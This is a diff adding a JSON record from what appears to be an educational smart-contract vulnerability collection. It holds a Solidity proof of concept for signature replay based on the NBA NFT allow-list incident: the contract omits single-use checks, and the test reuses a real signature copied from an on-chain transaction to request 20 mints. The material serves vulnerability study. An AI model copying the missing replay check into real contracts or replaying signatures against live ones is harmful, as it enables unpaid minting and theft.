@@ -1,0 +1,22 @@
+{
+  "id": "defivuln_signaturereplaynba",
+  "slug": "signaturereplay_signaturevulner",
+  "vuln_type": "Signature-Vulnerability",
+  "protocol_name": "SignatureReplayNBA",
+  "attack_date": "2026-04-13",
+  "tags": [
+    "DeFiVulnLabs",
+    "defivulnlabs",
+    "vulnerability-example",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Smart contract vulnerability example: SignatureReplayNBA",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.18;\n\nimport \"forge-std/Test.sol\";\n\n/*\nWe use NBA NFT incident as an example.\n\n‘Association NFT’ collection by the NBA, which triggers the ‘Allow list’ to sell out permanently. \n\nThis vulnerability could’ve allowed any malicious entity to mint several NFTs without paying any tokens. \n\nThis contract fails to verify that a signature can be used only once.\n*/\ninterface INBA {\n    struct vData {\n        bool mint_free;\n        uint256 max_mint;\n        address from;\n        uint256 start;\n        uint256 end;\n        uint256 eth_price;\n        uint256 dust_price;\n        bytes signature;\n    }\n\n    function mint_approved(\n        vData memory info,\n        uint256 number_of_items_requested,\n        uint16 _batchNumber\n    ) external;\n}\n\ncontract ContractTest is Test {\n    NBA NBAContract;\n\n    function testMintNFT() public {\n        NBAContract = new NBA();\n        // Copy any successful signature from etherscan.\n        // https://etherscan.io/tx/0x0555d3d7a9d1d5659cd99c69f15fb88da57307c3970678fb5e6547879bc548a6\n        INBA.vData memory info = INBA.vData({\n            mint_free: true,\n            max_mint: 1,\n            from: 0x23Bd1adaB0917A2Ed5007aA39e4040487BE2DAd1,\n            start: 0,\n            end: 5555555555,\n            eth_price: 0,\n            dust_price: 0,\n            signature: hex\"b3589c052ba90e14654d1fac78fb2fd9708355e1a686bed502f65e7ac0a47ad722dcc6c0dcc9445f608162648e000dcc8a845c2ed523202465dc9bdd239484b51b\"\n        });\n        INBA(address(NBAContract)).mint_approved(info, 20, 0);\n    }\n\n    receive() external payable {}\n}\n\ncontract NBA is Test {\n    uint16 public batchNumber;\n\n    address signer = 0x669F499e7BA51836BB76F7dD2bc3C1A37a5342D7;\n    struct vData {\n        bool mint_free;\n        uint256 max_mint;\n        address from;\n        uint256 start;\n        uint256 end;\n        uint256 eth_price;\n        uint256 dust_price;\n        bytes signature;\n    }\n\n    function mint_approved(\n        vData memory info,\n        uint256 number_of_items_requested,\n        uint16 _batchNumber\n    ) external view {\n        require(batchNumber == _batchNumber, \"!batch\");\n        // address from = msg.sender;\n        require(verify(info), \"Unauthorised access secret\"); // check whitelist\n        console.log(\n            \"Verified, you are in whitelist! You can mint:\",\n            number_of_items_requested\n        );\n        //_mintCards(number_of_items_requested, from);\n    }\n\n    function verify(vData memory info) public view returns (bool) {\n        require(info.from != address(0), \"INVALID_SIGNER\");\n        bytes memory cat = abi.encode(\n            info.from,\n            info.start,\n            info.end,\n            info.eth_price,\n            info.dust_price,\n            info.max_mint,\n            info.mint_free\n        );\n        // console.log(\"data-->\");\n        // console.logBytes(cat);\n        bytes32 hash = keccak256(cat);\n        // console.log(\"hash ->\");\n        //    console.logBytes32(hash);\n        require(info.signature.length == 65, \"Invalid signature length\");\n        bytes32 sigR;\n        bytes32 sigS;\n        uint8 sigV;\n        bytes memory signature = info.signature;\n        // ecrecover takes the signature parameters, and the only way to get them\n        // currently is to use assembly.\n        assembly {\n            sigR := mload(add(signature, 0x20))\n            sigS := mload(add(signature, 0x40))\n            sigV := byte(0, mload(add(signature, 0x60)))\n        }\n\n        bytes32 data = keccak256(\n            abi.encodePacked(\"\\x19Ethereum Signed Message:\\n32\", hash)\n        );\n        address recovered = ecrecover(data, sigV, sigR, sigS);\n        return signer == recovered;\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiVulnLabs",
+    "sol_path": "src/test/SignatureReplayNBA.sol",
+    "is_unlisted": true
+  }
+}
